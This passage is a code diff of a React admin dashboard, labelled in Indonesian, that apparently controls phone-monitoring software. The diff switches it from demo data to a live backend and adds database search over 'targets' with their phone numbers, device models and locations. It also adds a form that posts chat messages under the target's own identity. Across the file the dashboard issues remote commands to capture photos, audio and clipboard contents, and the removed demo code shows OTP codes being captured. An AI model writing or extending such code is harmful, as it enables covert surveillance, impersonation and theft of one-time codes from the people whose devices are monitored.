@@ -12,9 +12,9 @@ import {
   ChevronLeft,
   ChevronRight,
   Clipboard,
+  Clock,
   Database,
   Download,
-  Globe,
   HardDrive,
   Image as ImageIcon,
   MapPin,
@@ -36,24 +36,26 @@ import {
 } from "lucide-react";
 import {
   ADMIN_COMMANDS,
+  type ChatThreadSummary,
   type CommandAction,
+  type TargetSummaryApiItem,
   type TelemetryEventType,
   type TelemetryLogEntry,
 } from "../types";
 import {
+  fetchAdminTargets,
   fetchChatHistory,
+  fetchChatThreads,
   fetchMonitoringLogsWithLatency,
   resolveMediaUrl,
   sendAdminCommand,
+  sendChatMessage,
 } from "../api-client";
-import { MOCK_TELEMETRY_LOGS } from "../mock-data";
 import {
   buildEvidenceManifest,
   buildLogsCsv,
   detectCoLocations,
   evaluateGeofenceHits,
-  findWatchlistMatches,
-  parseWatchlistKeywords,
   triggerFileDownload,
   type WatchZone,
 } from "../utils";
@@ -63,25 +65,122 @@ type DashboardTab = "feed" | "chat_map" | "media" | "device" | "commands";
 type DeviceSubTab =
   "contacts" | "apps" | "calls" | "sms" | "clipboard" | "notifications" | "security" | "network";
 
-const DEFAULT_API_URL = process.env.NEXT_PUBLIC_API_BASE_URL || "http://localhost:3000";
-const STORAGE_KEY = "sundawa_admin_config_v1";
+const DEFAULT_API_URL =
+  process.env.NEXT_PUBLIC_API_BASE_URL || "https://backend-unicorn.sundawa.net";
+const STORAGE_KEY = "sundawa_admin_live_config_v1";
+const RECENT_TARGETS_KEY = "sundawa_recent_targets_v1";
+const TARGET_SEARCH_PAGE_SIZE = 8;
+
+function getTargetInitials(target: TargetSummaryApiItem): string {
+  const label = (target.user_name ?? target.user_id).trim();
+  const words = label.split(/\s+/).filter(Boolean);
+  if (words.length >= 2) {
+    return `${words[0][0] ?? ""}${words[1][0] ?? ""}`.toUpperCase();
+  }
+  return label.slice(0, 2).toUpperCase() || "TG";
+}
+
+function TargetPickerCard({
+  target,
+  isSelected,
+  onSelect,
+  onEnter,
+}: {
+  target: TargetSummaryApiItem;
+  isSelected: boolean;
+  onSelect: () => void;
+  onEnter: () => void;
+}) {
+  const battery = target.deviceInfo?.batteryLevel;
+  return (
+    <button
+      type="button"
+      onClick={onSelect}
+      onDoubleClick={onEnter}
+      className={`w-full px-4 py-3 rounded-xl border text-left transition-all flex items-center justify-between gap-3 group ${
+        isSelected
+          ? "bg-amber-500/12 border-amber-400/80 shadow-[0_0_0_1px_rgba(251,191,36,0.2)]"
+          : "bg-slate-950/75 border-slate-800/90 hover:border-slate-700 hover:bg-slate-900/90"
+      }`}
+    >
+      <div className="flex items-center gap-3.5 min-w-0">
+        <div
+          className={`w-10 h-10 rounded-xl font-bold text-xs flex items-center justify-center shrink-0 transition-colors ${
+            isSelected
+              ? "bg-amber-500 text-slate-950"
+              : "bg-slate-800/90 text-slate-200 group-hover:bg-slate-700"
+          }`}
+        >
+          {getTargetInitials(target)}
+        </div>
+        <div className="min-w-0 space-y-1">
+          <div className="flex items-center gap-2 flex-wrap">
+            <span className="text-sm font-bold text-white truncate">
+              {target.user_name ?? target.user_id}
+            </span>
+            <span className="text-[11px] font-mono px-1.5 py-0.5 rounded-md bg-slate-800/90 text-amber-300 border border-slate-700/70">
+              {target.user_id}
+            </span>
+          </div>
+          <div className="flex flex-wrap items-center gap-x-3 gap-y-0.5 text-[11px] text-slate-400 font-mono">
+            <span className="inline-flex items-center gap-1 truncate">
+              <Phone className="w-3 h-3 text-slate-500 shrink-0" />
+              {target.deviceInfo?.phoneNumber ?? "-"}
+            </span>
+            {target.deviceInfo?.model && (
+              <span className="inline-flex items-center gap-1 truncate max-w-[180px]">
+                <Smartphone className="w-3 h-3 text-slate-500 shrink-0" />
+                {target.deviceInfo.model}
+              </span>
+            )}
+            <span className="inline-flex items-center gap-1 truncate">
+              <MapPin className="w-3 h-3 text-slate-500 shrink-0" />
+              {target.location?.label ?? "Lokasi belum tersedia"}
+            </span>
+          </div>
+        </div>
+      </div>
+
+      <div className="shrink-0 flex flex-col items-end gap-1">
+        {isSelected ? (
+          <span className="text-[10px] font-bold px-2.5 py-1 rounded-full bg-amber-500 text-slate-950">
+            Dipilih
+          </span>
+        ) : (
+          <span className="text-[11px] font-semibold text-slate-400 group-hover:text-amber-300 transition-colors">
+            Pilih
+          </span>
+        )}
+        {battery !== undefined && (
+          <span className="text-[10px] font-mono text-slate-500">Bat {battery}%</span>
+        )}
+      </div>
+    </button>
+  );
+}
 
 export function AdminDashboard() {
   const [selectedUser, setSelectedUser] = useState<string | null>(null);
-  const [pickerTargetId, setPickerTargetId] = useState<string>("");
+  const [selectedPreviewTarget, setSelectedPreviewTarget] = useState<TargetSummaryApiItem | null>(
+    null
+  );
   const [targetSearch, setTargetSearch] = useState<string>("");
+  const [targetPage, setTargetPage] = useState<number>(1);
   const [settingsOpen, setSettingsOpen] = useState<boolean>(false);
 
   const [activeTab, setActiveTab] = useState<DashboardTab>("feed");
   const [deviceSubTab, setDeviceSubTab] = useState<DeviceSubTab>("contacts");
 
-  const [mode, setMode] = useState<"demo" | "live">("demo");
-  const [apiBaseUrl, setApiBaseUrl] = useState(DEFAULT_API_URL);
+  const apiBaseUrl = DEFAULT_API_URL;
   const [pollIntervalSec, setPollIntervalSec] = useState<number>(0);
-  const [watchlistInput, setWatchlistInput] = useState<string>("otp, token, koordinasi, manifest");
-  const [latencyMs, setLatencyMs] = useState<number | null>(null);
 
-  const [logs, setLogs] = useState<TelemetryLogEntry[]>(MOCK_TELEMETRY_LOGS);
+  const [apiTargets, setApiTargets] = useState<TargetSummaryApiItem[]>([]);
+  const [recentTargets, setRecentTargets] = useState<TargetSummaryApiItem[]>([]);
+  const [targetsTotal, setTargetsTotal] = useState<number>(0);
+  const [searchTotal, setSearchTotal] = useState<number>(0);
+  const [targetsLoading, setTargetsLoading] = useState<boolean>(false);
+
+  const [logs, setLogs] = useState<TelemetryLogEntry[]>([]);
   const [eventFilter, setEventFilter] = useState<TelemetryEventType | "ALL">("ALL");
   const [feedSearch, setFeedSearch] = useState<string>("");
   const [feedPage, setFeedPage] = useState<number>(1);
@@ -101,30 +200,37 @@ export function AdminDashboard() {
   const [threadChatId, setThreadChatId] = useState<string | null>(null);
   const [threadMessages, setThreadMessages] = useState<TelemetryLogEntry[]>([]);
   const [threadLoading, setThreadLoading] = useState<boolean>(false);
+  const [threadReplyText, setThreadReplyText] = useState<string>("");
+  const [sendingReply, setSendingReply] = useState<boolean>(false);
+  const [liveThreads, setLiveThreads] = useState<ChatThreadSummary[]>([]);
 
   const [loading, setLoading] = useState(false);
   const [statusBanner, setStatusBanner] = useState<{ type: "ok" | "err"; text: string } | null>(
     null
   );
 
-  // Hydrate persisted settings from localStorage asynchronously
+  // Hydrate persisted settings & recent target history from localStorage asynchronously
   useEffect(() => {
     let cancelled = false;
     Promise.resolve().then(() => {
       if (cancelled || typeof window === "undefined") return;
       try {
         const raw = window.localStorage.getItem(STORAGE_KEY);
-        if (!raw) return;
-        const parsed = JSON.parse(raw) as {
-          mode?: "demo" | "live";
-          apiBaseUrl?: string;
-          pollIntervalSec?: number;
-          watchlistInput?: string;
-        };
-        if (parsed.mode === "live" || parsed.mode === "demo") setMode(parsed.mode);
-        if (parsed.apiBaseUrl) setApiBaseUrl(parsed.apiBaseUrl);
-        if (typeof parsed.pollIntervalSec === "number") setPollIntervalSec(parsed.pollIntervalSec);
-        if (typeof parsed.watchlistInput === "string") setWatchlistInput(parsed.watchlistInput);
+        if (raw) {
+          const parsed = JSON.parse(raw) as {
+            pollIntervalSec?: number;
+          };
+          if (typeof parsed.pollIntervalSec === "number") {
+            setPollIntervalSec(parsed.pollIntervalSec);
+          }
+        }
+        const recentRaw = window.localStorage.getItem(RECENT_TARGETS_KEY);
+        if (recentRaw) {
+          const parsedRecent = JSON.parse(recentRaw) as TargetSummaryApiItem[];
+          if (Array.isArray(parsedRecent)) {
+            setRecentTargets(parsedRecent.slice(0, 5));
+          }
+        }
       } catch {
         // ignore invalid localStorage
       }
@@ -134,155 +240,198 @@ export function AdminDashboard() {
     };
   }, []);
 
+  const persistRecentTarget = useCallback((target: TargetSummaryApiItem) => {
+    setRecentTargets((prev) => {
+      const next = [target, ...prev.filter((t) => t.user_id !== target.user_id)].slice(0, 5);
+      if (typeof window !== "undefined") {
+        try {
+          window.localStorage.setItem(RECENT_TARGETS_KEY, JSON.stringify(next));
+        } catch {
+          // ignore quota errors
+        }
+      }
+      return next;
+    });
+  }, []);
+
+  const clearRecentTargets = useCallback(() => {
+    setRecentTargets([]);
+    if (typeof window !== "undefined") {
+      try {
+        window.localStorage.removeItem(RECENT_TARGETS_KEY);
+      } catch {
+        // ignore storage errors
+      }
+    }
+  }, []);
+
   const persistConfig = useCallback(
-    (next: {
-      mode?: "demo" | "live";
-      apiBaseUrl?: string;
-      pollIntervalSec?: number;
-      watchlistInput?: string;
-    }) => {
+    (next: { pollIntervalSec?: number }) => {
       if (typeof window === "undefined") return;
       try {
         const payload = {
-          mode: next.mode ?? mode,
-          apiBaseUrl: next.apiBaseUrl ?? apiBaseUrl,
           pollIntervalSec: next.pollIntervalSec ?? pollIntervalSec,
-          watchlistInput: next.watchlistInput ?? watchlistInput,
         };
         window.localStorage.setItem(STORAGE_KEY, JSON.stringify(payload));
       } catch {
         // ignore quota errors
       }
     },
-    [mode, apiBaseUrl, pollIntervalSec, watchlistInput]
+    [pollIntervalSec]
   );
 
+  // Search-first query against GET /api/admin/targets (only loads rows when searching)
+  useEffect(() => {
+    let cancelled = false;
+    const query = targetSearch.trim();
+    const timer = setTimeout(
+      () => {
+        setTargetsLoading(true);
+        if (!query) {
+          fetchAdminTargets(apiBaseUrl, { page: 1, limit: 1 })
+            .then((res) => {
+              if (!cancelled) {
+                setApiTargets([]);
+                setSearchTotal(0);
+                setTargetsTotal(res.total ?? res.items?.length ?? 0);
+                setStatusBanner(null);
+              }
+            })
+            .catch((err) => {
+              if (!cancelled) {
+                setApiTargets([]);
+                setSearchTotal(0);
+                setStatusBanner({
+                  type: "err",
+                  text: err instanceof Error ? err.message : "Gagal memuat data target",
+                });
+              }
+            })
+            .finally(() => {
+              if (!cancelled) setTargetsLoading(false);
+            });
+          return;
+        }
+
+        fetchAdminTargets(apiBaseUrl, {
+          q: query,
+          page: targetPage,
+          limit: TARGET_SEARCH_PAGE_SIZE,
+        })
+          .then((res) => {
+            if (!cancelled) {
+              setApiTargets(res.items ?? []);
+              setSearchTotal(res.total ?? res.items?.length ?? 0);
+              setStatusBanner(null);
+            }
+          })
+          .catch((err) => {
+            if (!cancelled) {
+              setApiTargets([]);
+              setSearchTotal(0);
+              setStatusBanner({
+                type: "err",
+                text: err instanceof Error ? err.message : "Gagal mencari target di database",
+              });
+            }
+          })
+          .finally(() => {
+            if (!cancelled) setTargetsLoading(false);
+          });
+      },
+      query ? 250 : 0
+    );
+
+    return () => {
+      cancelled = true;
+      clearTimeout(timer);
+    };
+  }, [apiBaseUrl, targetSearch, targetPage]);
+
   const loadData = useCallback(async () => {
-    if (mode === "demo") {
-      setLogs(MOCK_TELEMETRY_LOGS);
-      setLatencyMs(null);
-      return;
-    }
     setLoading(true);
     setStatusBanner(null);
     try {
-      const res = await fetchMonitoringLogsWithLatency(apiBaseUrl);
+      const res = await fetchMonitoringLogsWithLatency(apiBaseUrl, { limit: 500 });
       setLogs(res.logs);
-      setLatencyMs(res.latencyMs);
+      try {
+        const threads = await fetchChatThreads(apiBaseUrl, selectedUser ?? undefined);
+        setLiveThreads(threads);
+      } catch {
+        // optional threads list
+      }
     } catch (err) {
-      setLatencyMs(null);
       setStatusBanner({
         type: "err",
-        text: err instanceof Error ? err.message : "Gagal terhubung ke Backend API",
+        text: err instanceof Error ? err.message : "Gagal memuat data pemantauan",
       });
     } finally {
       setLoading(false);
     }
-  }, [mode, apiBaseUrl]);
+  }, [apiBaseUrl, selectedUser]);
 
+  // Initial & reactive live fetch when entering dashboard
   useEffect(() => {
-    if (mode !== "live") return;
+    if (!selectedUser) return;
     let cancelled = false;
-    fetchMonitoringLogsWithLatency(apiBaseUrl)
+    fetchMonitoringLogsWithLatency(apiBaseUrl, { limit: 500 })
       .then((res) => {
         if (!cancelled) {
           setLogs(res.logs);
-          setLatencyMs(res.latencyMs);
           setStatusBanner(null);
         }
       })
       .catch((err) => {
         if (!cancelled) {
-          setLatencyMs(null);
           setStatusBanner({
             type: "err",
-            text: err instanceof Error ? err.message : "Gagal terhubung ke Backend API",
+            text: err instanceof Error ? err.message : "Gagal memuat data pemantauan",
           });
         }
       });
+
+    fetchChatThreads(apiBaseUrl, selectedUser)
+      .then((threads) => {
+        if (!cancelled) setLiveThreads(threads);
+      })
+      .catch(() => {
+        // ignore if empty
+      });
+
     return () => {
       cancelled = true;
     };
-  }, [mode, apiBaseUrl]);
+  }, [apiBaseUrl, selectedUser]);
 
   useEffect(() => {
-    if (pollIntervalSec <= 0 || mode !== "live") return;
+    if (pollIntervalSec <= 0 || !selectedUser) return;
     const id = setInterval(() => {
       loadData();
     }, pollIntervalSec * 1000);
     return () => clearInterval(id);
-  }, [pollIntervalSec, mode, loadData]);
+  }, [pollIntervalSec, selectedUser, loadData]);
 
-  const watchlistKeywords = useMemo(() => parseWatchlistKeywords(watchlistInput), [watchlistInput]);
+  const selectedTarget = useMemo(() => {
+    if (!selectedUser) return null;
+    const fromTargets =
+      apiTargets.find((t) => t.user_id === selectedUser) ??
+      recentTargets.find((t) => t.user_id === selectedUser);
+    const userLogs = logs.filter((l) => l.user_id === selectedUser);
+    const latestWithDev = userLogs.find((l) => l.deviceInfo);
+    const latestWithLoc = userLogs.find((l) => l.location);
+    const latestLifecycle = userLogs.find((l) => l.state);
 
-  const targetSummaries = useMemo(() => {
-    const map = new Map<
-      string,
-      {
-        id: string;
-        name: string;
-        model?: string;
-        phoneNumber?: string;
-        battery?: number;
-        network?: string;
-        locationLabel?: string;
-        coords?: string;
-        appState?: "FOREGROUND" | "BACKGROUND";
-        totalLogs: number;
-      }
-    >();
-    logs.forEach((l) => {
-      const existing = map.get(l.user_id);
-      if (!existing) {
-        map.set(l.user_id, {
-          id: l.user_id,
-          name: l.user_name ?? l.user_id,
-          model: l.deviceInfo?.model,
-          phoneNumber: l.deviceInfo?.phoneNumber,
-          battery: l.deviceInfo?.batteryLevel,
-          network: l.deviceInfo?.networkType,
-          locationLabel: l.location?.label,
-          coords: l.location
-            ? `${l.location.latitude.toFixed(4)}, ${l.location.longitude.toFixed(4)}`
-            : undefined,
-          appState: l.state,
-          totalLogs: 1,
-        });
-      } else {
-        existing.totalLogs += 1;
-        if (!existing.model && l.deviceInfo?.model) existing.model = l.deviceInfo.model;
-        if (!existing.phoneNumber && l.deviceInfo?.phoneNumber)
-          existing.phoneNumber = l.deviceInfo.phoneNumber;
-        if (existing.battery === undefined && l.deviceInfo?.batteryLevel !== undefined)
-          existing.battery = l.deviceInfo.batteryLevel;
-        if (!existing.network && l.deviceInfo?.networkType)
-          existing.network = l.deviceInfo.networkType;
-        if (!existing.locationLabel && l.location?.label) existing.locationLabel = l.location.label;
-        if (!existing.coords && l.location)
-          existing.coords = `${l.location.latitude.toFixed(4)}, ${l.location.longitude.toFixed(4)}`;
-        if (!existing.appState && l.state) existing.appState = l.state;
-      }
-    });
-    return Array.from(map.values());
-  }, [logs]);
-
-  const filteredPickerTargets = useMemo(() => {
-    const q = targetSearch.trim().toLowerCase();
-    if (!q) return targetSummaries;
-    return targetSummaries.filter(
-      (t) =>
-        t.id.toLowerCase().includes(q) ||
-        t.name.toLowerCase().includes(q) ||
-        (t.phoneNumber ?? "").toLowerCase().includes(q) ||
-        (t.model ?? "").toLowerCase().includes(q) ||
-        (t.locationLabel ?? "").toLowerCase().includes(q)
-    );
-  }, [targetSummaries, targetSearch]);
-
-  const selectedTarget = useMemo(
-    () => (selectedUser ? (targetSummaries.find((t) => t.id === selectedUser) ?? null) : null),
-    [selectedUser, targetSummaries]
-  );
+    return {
+      id: selectedUser,
+      name: fromTargets?.user_name ?? userLogs[0]?.user_name ?? selectedUser,
+      model: fromTargets?.deviceInfo?.model ?? latestWithDev?.deviceInfo?.model,
+      phoneNumber: fromTargets?.deviceInfo?.phoneNumber ?? latestWithDev?.deviceInfo?.phoneNumber,
+      battery: fromTargets?.deviceInfo?.batteryLevel ?? latestWithDev?.deviceInfo?.batteryLevel,
+      network: fromTargets?.deviceInfo?.networkType ?? latestWithDev?.deviceInfo?.networkType,
+      locationLabel: fromTargets?.location?.label ?? latestWithLoc?.location?.label,
+      appState: latestLifecycle?.state,
+    };
+  }, [selectedUser, apiTargets, recentTargets, logs]);
 
   const targetAllLogs = useMemo(() => {
     if (!selectedUser) return logs;
@@ -309,11 +458,6 @@ export function AdminDashboard() {
   const mediaLogs = useMemo(
     () => targetAllLogs.filter((l) => l.type === "SNAPSHOT" || l.type === "AUDIO"),
     [targetAllLogs]
-  );
-
-  const watchlistHitsCount = useMemo(
-    () => targetAllLogs.filter((l) => findWatchlistMatches(l, watchlistKeywords).length > 0).length,
-    [targetAllLogs, watchlistKeywords]
   );
 
   const geofenceHits = useMemo(
@@ -344,16 +488,8 @@ export function AdminDashboard() {
     setThreadChatId(chatId);
     setThreadLoading(true);
     try {
-      if (mode === "demo") {
-        const msgs = logs
-          .filter((l) => l.type === "CHAT" && l.chat_id === chatId)
-          .slice()
-          .sort((a, b) => new Date(a.timestamp).getTime() - new Date(b.timestamp).getTime());
-        setThreadMessages(msgs);
-      } else {
-        const res = await fetchChatHistory(apiBaseUrl, chatId);
-        setThreadMessages(res.messages ?? []);
-      }
+      const res = await fetchChatHistory(apiBaseUrl, chatId);
+      setThreadMessages(res.messages ?? []);
     } catch (err) {
       setStatusBanner({
         type: "err",
@@ -362,6 +498,33 @@ export function AdminDashboard() {
       setThreadMessages([]);
     } finally {
       setThreadLoading(false);
+    }
+  }
+
+  async function handleSendThreadReply(e: React.FormEvent) {
+    e.preventDefault();
+    if (!threadChatId || !threadReplyText.trim() || !selectedUser) return;
+    setSendingReply(true);
+    try {
+      const receiverId =
+        threadMessages.find((m) => m.sender_id && m.sender_id !== selectedUser)?.sender_id ??
+        "target_02";
+      const created = await sendChatMessage(apiBaseUrl, threadChatId, {
+        user_id: selectedUser,
+        user_name: selectedTarget?.name ?? selectedUser,
+        sender_id: selectedUser,
+        receiver_id: receiverId,
+        message: threadReplyText.trim(),
+      });
+      setThreadMessages((prev) => [...prev, created]);
+      setThreadReplyText("");
+    } catch (err) {
+      setStatusBanner({
+        type: "err",
+        text: err instanceof Error ? err.message : "Gagal mengirim balasan chat",
+      });
+    } finally {
+      setSendingReply(false);
     }
   }
 
@@ -374,55 +537,6 @@ export function AdminDashboard() {
       return;
     }
     setStatusBanner(null);
-    if (mode === "demo") {
-      const nowIso = new Date().toISOString();
-      const targetName = selectedTarget?.name ?? selectedUser;
-      const demoId = `log-demo-${logs.length + 1}`;
-      let simulatedEntry: TelemetryLogEntry = {
-        id: demoId,
-        type: "HEARTBEAT",
-        user_id: selectedUser,
-        user_name: targetName,
-        timestamp: nowIso,
-        deviceInfo: { batteryLevel: 82, networkType: "5G" },
-      };
-
-      if (action === "CAPTURE_PHOTO") {
-        simulatedEntry = {
-          id: demoId,
-          type: "SNAPSHOT",
-          user_id: selectedUser,
-          user_name: targetName,
-          timestamp: nowIso,
-          imageUrl: MOCK_TELEMETRY_LOGS.find((l) => l.type === "SNAPSHOT")?.imageUrl,
-        };
-      } else if (action === "CAPTURE_AUDIO") {
-        simulatedEntry = {
-          id: demoId,
-          type: "AUDIO",
-          user_id: selectedUser,
-          user_name: targetName,
-          timestamp: nowIso,
-          audioUrl: MOCK_TELEMETRY_LOGS.find((l) => l.type === "AUDIO")?.audioUrl,
-        };
-      } else if (action === "CHECK_CLIPBOARD") {
-        simulatedEntry = {
-          id: demoId,
-          type: "CLIPBOARD",
-          user_id: selectedUser,
-          user_name: targetName,
-          timestamp: nowIso,
-          clipboardText: `[Demo Result ${nowIso.slice(11, 19)}] OTP konfirmasi: #9921`,
-        };
-      }
-
-      setLogs((prev) => [simulatedEntry, ...prev]);
-      setStatusBanner({
-        type: "ok",
-        text: `[Demo Mode] Perintah ${action} dieksekusi untuk ${selectedUser} dan log hasil ditambahkan ke Live Feed.`,
-      });
-      return;
-    }
     try {
       const res = await sendAdminCommand(apiBaseUrl, selectedUser, action);
       setStatusBanner({ type: "ok", text: res.message || `Command ${action} terkirim.` });
@@ -448,7 +562,7 @@ export function AdminDashboard() {
         <div className="flex items-center justify-between">
           <div className="flex items-center gap-2">
             <Settings className="w-5 h-5 text-slate-700" />
-            <h2 className="text-base font-bold">Pengaturan API & Watchlist</h2>
+            <h2 className="text-base font-bold">Pengaturan</h2>
           </div>
           <button
             type="button"
@@ -460,60 +574,8 @@ export function AdminDashboard() {
         </div>
 
         <div className="space-y-1.5">
-          <label className="block text-xs font-semibold text-slate-700">Mode Sumber Data</label>
-          <div className="inline-flex rounded-xl border border-slate-200 p-1 bg-slate-100 text-xs font-semibold">
-            <button
-              type="button"
-              onClick={() => {
-                setMode("demo");
-                setLogs(MOCK_TELEMETRY_LOGS);
-                setLatencyMs(null);
-                setStatusBanner(null);
-                persistConfig({ mode: "demo" });
-              }}
-              className={`px-4 py-2 rounded-lg transition-colors ${
-                mode === "demo" ? "bg-white text-slate-900 shadow-sm" : "text-slate-500"
-              }`}
-            >
-              Demo Preview
-            </button>
-            <button
-              type="button"
-              onClick={() => {
-                setMode("live");
-                persistConfig({ mode: "live" });
-              }}
-              className={`px-4 py-2 rounded-lg transition-colors ${
-                mode === "live" ? "bg-emerald-600 text-white shadow-sm" : "text-slate-500"
-              }`}
-            >
-              Live Backend API
-            </button>
-          </div>
-        </div>
-
-        <div className="space-y-1.5">
           <label className="block text-xs font-semibold text-slate-700">
-            URL Server Backend Eksternal
-          </label>
-          <div className="flex items-center gap-2 bg-slate-50 border border-slate-200 rounded-xl px-3 py-2">
-            <Globe className="w-4 h-4 text-slate-400 shrink-0" />
-            <input
-              type="url"
-              value={apiBaseUrl}
-              onChange={(e) => {
-                setApiBaseUrl(e.target.value);
-                persistConfig({ apiBaseUrl: e.target.value });
-              }}
-              placeholder="http://localhost:3000"
-              className="text-sm font-mono bg-transparent focus:outline-none w-full"
-            />
-          </div>
-        </div>
-
-        <div className="space-y-1.5">
-          <label className="block text-xs font-semibold text-slate-700">
-            Auto-Polling Interval (Saat Live API)
+            Auto-Polling Interval
           </label>
           <select
             value={pollIntervalSec}
@@ -530,22 +592,6 @@ export function AdminDashboard() {
           </select>
         </div>
 
-        <div className="space-y-1.5">
-          <label className="block text-xs font-semibold text-slate-700">
-            Keyword Watchlist (pisahkan koma)
-          </label>
-          <input
-            type="text"
-            value={watchlistInput}
-            onChange={(e) => {
-              setWatchlistInput(e.target.value);
-              persistConfig({ watchlistInput: e.target.value });
-            }}
-            placeholder="otp, token, koordinasi, manifest"
-            className="w-full px-3 py-2 rounded-xl border border-slate-200 text-xs font-mono bg-slate-50"
-          />
-        </div>
-
         <div className="flex justify-end gap-2 pt-2">
           <button
             type="button"
@@ -557,12 +603,12 @@ export function AdminDashboard() {
           <button
             type="button"
             onClick={() => {
-              loadData();
+              if (selectedUser) loadData();
               setSettingsOpen(false);
             }}
             className="px-4 py-2 rounded-xl bg-slate-900 hover:bg-slate-800 text-white text-xs font-bold"
           >
-            Terapkan & Muat Data
+            Simpan & Muat Ulang
           </button>
         </div>
       </div>
@@ -627,67 +673,100 @@ export function AdminDashboard() {
             })
           )}
         </div>
+
+        <form
+          onSubmit={handleSendThreadReply}
+          className="p-3.5 border-t border-slate-200 bg-white flex items-center gap-2 rounded-b-2xl"
+        >
+          <input
+            type="text"
+            value={threadReplyText}
+            onChange={(e) => setThreadReplyText(e.target.value)}
+            placeholder="Kirim pesan ke thread ini..."
+            className="flex-1 px-3.5 py-2 rounded-xl border border-slate-200 text-xs focus:outline-none focus:ring-2 focus:ring-amber-400"
+          />
+          <button
+            type="submit"
+            disabled={sendingReply || !threadReplyText.trim()}
+            className="px-4 py-2 rounded-xl bg-slate-900 hover:bg-slate-800 text-white text-xs font-bold flex items-center gap-1.5 disabled:opacity-50"
+          >
+            <Send className="w-3.5 h-3.5" /> Kirim
+          </button>
+        </form>
       </div>
     </div>
   );
 
   // =========================================================================
-  // STAGE 1: HALAMAN PILIH TARGET (Search + Dropdown + Tombol Setting di Kanan Atas)
+  // STAGE 1: HALAMAN PILIH TARGET (Search-First Command Console, Tanpa Header)
   // =========================================================================
   if (!selectedUser) {
-    const activePreviewId = pickerTargetId || filteredPickerTargets[0]?.id || "";
-    const activePreviewTarget = targetSummaries.find((t) => t.id === activePreviewId) ?? null;
+    const trimmedQuery = targetSearch.trim();
+    const isSearching = trimmedQuery.length > 0;
+    const totalSearchPages = Math.max(1, Math.ceil(searchTotal / TARGET_SEARCH_PAGE_SIZE));
+    const enterTargetDashboard = (target: TargetSummaryApiItem) => {
+      persistRecentTarget(target);
+      setSelectedPreviewTarget(target);
+      setSelectedUser(target.user_id);
+      setActiveTab("feed");
+      setFeedPage(1);
+    };
 
     return (
-      <div className="min-h-screen bg-slate-950 text-slate-100 flex flex-col">
+      <div className="relative min-h-screen bg-slate-950 text-slate-100 flex flex-col overflow-hidden">
         {settingsModal}
 
-        <header className="px-6 py-4 flex items-center justify-between border-b border-slate-800/80">
-          <div className="flex items-center gap-2.5">
-            <div className="w-8 h-8 rounded-lg bg-amber-500 text-slate-950 font-extrabold flex items-center justify-center text-xs">
-              AD
-            </div>
-            <div>
-              <h1 className="text-sm font-bold text-white leading-tight">
-                Admin Monitoring Dashboard
-              </h1>
-              <p className="text-[11px] font-mono text-slate-400">
-                Sumber:{" "}
-                {mode === "live"
-                  ? `Live API (${apiBaseUrl})${latencyMs !== null ? ` • ${latencyMs}ms` : ""}`
-                  : "Demo Preview"}
-              </p>
-            </div>
-          </div>
+        {/* Subtle tactical coordinate backdrop */}
+        <div
+          aria-hidden="true"
+          className="pointer-events-none fixed inset-0 opacity-35"
+          style={{
+            backgroundImage:
+              "radial-gradient(circle at 50% 20%, rgba(245, 158, 11, 0.12), transparent 55%), linear-gradient(to right, rgba(148, 163, 184, 0.06) 1px, transparent 1px), linear-gradient(to bottom, rgba(148, 163, 184, 0.06) 1px, transparent 1px)",
+            backgroundSize: "100% 100%, 40px 40px, 40px 40px",
+          }}
+        />
 
+        {/* Floating compact settings trigger (tanpa header bar) */}
+        <div className="absolute top-4 right-4 sm:top-6 sm:right-6 z-20">
           <button
             type="button"
             onClick={() => setSettingsOpen(true)}
-            className="px-3.5 py-2 rounded-xl bg-slate-900 hover:bg-slate-800 border border-slate-700 text-slate-200 text-xs font-semibold flex items-center gap-2"
+            className="px-3.5 py-2 rounded-full bg-slate-900/85 hover:bg-slate-800 backdrop-blur-md border border-slate-700/80 text-slate-200 text-xs font-semibold flex items-center gap-2 shadow-lg transition-colors"
           >
-            <Settings className="w-4 h-4 text-amber-400" />
-            Pengaturan API
+            <Settings className="w-3.5 h-3.5 text-amber-400" />
+            <span>Pengaturan</span>
           </button>
-        </header>
+        </div>
 
-        <main className="flex-1 flex items-center justify-center p-4">
-          <div className="w-full max-w-xl bg-slate-900 border border-slate-800 rounded-2xl p-6 md:p-8 shadow-2xl space-y-6">
-            <div className="space-y-1.5">
-              <span className="inline-flex items-center gap-1.5 px-2.5 py-0.5 rounded-full bg-amber-500/15 text-amber-300 border border-amber-400/30 text-[11px] font-mono font-semibold">
-                <Users className="w-3.5 h-3.5" /> {targetSummaries.length} Target Tersedia
-              </span>
-              <h2 className="text-2xl font-bold text-white">Pilih Target Pemantauan</h2>
-              <p className="text-xs text-slate-400">
-                Cari dan pilih target dari dropdown di bawah ini untuk membuka dashboard pemantauan.
+        <main className="relative z-10 flex-1 flex items-center justify-center px-4 py-12 sm:px-6">
+          <div className="w-full max-w-2xl space-y-6">
+            {/* Typographic hero lockup */}
+            <div className="text-center space-y-3">
+              <div className="inline-flex items-center gap-2 px-3 py-1 rounded-full bg-slate-900/90 border border-slate-800 text-xs font-mono text-slate-300 shadow-sm">
+                <span className="w-2 h-2 rounded-full bg-emerald-400 animate-pulse" />
+                <span>
+                  {targetsLoading && !isSearching
+                    ? "Menghubungkan database target..."
+                    : `${targetsTotal.toLocaleString("id-ID")} Target Terdaftar`}
+                </span>
+              </div>
+
+              <h1 className="text-3xl sm:text-4xl font-extrabold tracking-tight text-white">
+                Pusat Pemantauan Target
+              </h1>
+              <p className="text-sm text-slate-400 max-w-lg mx-auto">
+                Cari perangkat atau akun target langsung dari database untuk membuka telemetri, peta
+                lokasi, percakapan, dan kendali jarak jauh.
               </p>
             </div>
 
             {statusBanner && (
               <div
-                className={`p-3 rounded-xl border text-xs flex items-center gap-2 ${
+                className={`p-3.5 rounded-xl border text-xs flex items-center gap-2.5 ${
                   statusBanner.type === "ok"
-                    ? "bg-emerald-950/60 border-emerald-700 text-emerald-200"
-                    : "bg-rose-950/60 border-rose-700 text-rose-200"
+                    ? "bg-emerald-950/70 border-emerald-700 text-emerald-200"
+                    : "bg-rose-950/70 border-rose-700 text-rose-200"
                 }`}
               >
                 <AlertCircle className="w-4 h-4 shrink-0" />
@@ -695,78 +774,213 @@ export function AdminDashboard() {
               </div>
             )}
 
-            <div className="space-y-4">
-              <div>
-                <label className="block text-xs font-semibold text-slate-300 mb-1.5">
-                  Cari Target (UID, Nama, Nomor HP, Model, atau Kota)
-                </label>
-                <div className="relative">
-                  <Search className="w-4 h-4 text-slate-400 absolute left-3.5 top-1/2 -translate-y-1/2" />
+            {/* Elevated Command-Palette Launcher */}
